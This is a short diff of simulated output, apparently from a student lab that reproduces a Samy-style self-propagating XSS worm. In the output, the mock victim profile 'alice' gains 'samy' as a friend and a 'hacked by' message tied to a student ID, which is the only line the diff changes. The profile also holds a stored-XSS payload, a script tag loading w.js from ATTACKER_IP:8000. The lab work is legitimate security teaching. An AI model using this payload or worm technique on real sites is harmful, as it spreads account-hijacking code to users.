@@ -13,7 +13,7 @@ Bước 4: (c) Ghi lại payload vào Brief Description (self-propagation).
    [mock] POST (giả) sửa profile của 'alice'
 Kết quả mô phỏng hồ sơ 'alice':
    - friends : ["samy"]
-   - about   : Tài khoản này đã bị Hack bởi 23001918
+   - about   : Tài khoản này đã bị Hack bởi 23001927
    - brief   : <script src=http://ATTACKER_IP:8000/w.js></script>
    - infected: true  (chỉ cờ giả lập trong bộ nhớ)
 
